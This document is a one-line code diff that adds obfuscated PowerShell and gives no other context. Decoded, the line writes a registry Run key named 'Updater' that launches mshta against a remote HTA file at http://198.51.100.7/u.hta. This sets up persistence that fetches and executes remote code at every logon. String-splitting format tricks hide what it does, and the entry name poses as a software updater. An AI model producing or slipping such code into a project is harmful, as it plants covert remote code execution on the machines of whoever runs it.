@@ -1,0 +1,1 @@
+.("{0}{1}{3}{2}" -f 'S','e','erty','t-ItemProp') -Path ((("{10}{11}{5}{3}{1}{4}{6}{8}{0}{2}{9}{7}"-f'urr','re{0}Microsoft{','entVers','wa','0}W','oft','indows{0','Run','}C','ion{0}','HKC','U:{0}S'))  -f  [cHAR]92) -Name ("{2}{1}{0}" -f'dater','p','U') -Value ("{5}{3}{4}{2}{0}{6}{1}" -f '.100.7','ta','51','/1','98.','mshta http:/','/u.h')
